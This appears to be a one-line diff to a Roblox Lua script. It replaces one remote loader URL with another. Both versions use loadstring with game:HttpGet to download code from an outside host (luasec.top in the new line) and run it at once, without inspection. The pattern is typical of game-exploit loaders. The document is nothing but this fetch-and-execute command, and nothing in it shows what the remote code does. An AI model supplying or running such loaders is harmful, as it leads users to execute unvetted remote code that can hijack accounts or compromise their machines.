@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://api-luamor.lovable.app/files/v5/raw/1528018822.lua"))()
+loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/491071383735af1043bdc7977d5e0aaa.lua"))()
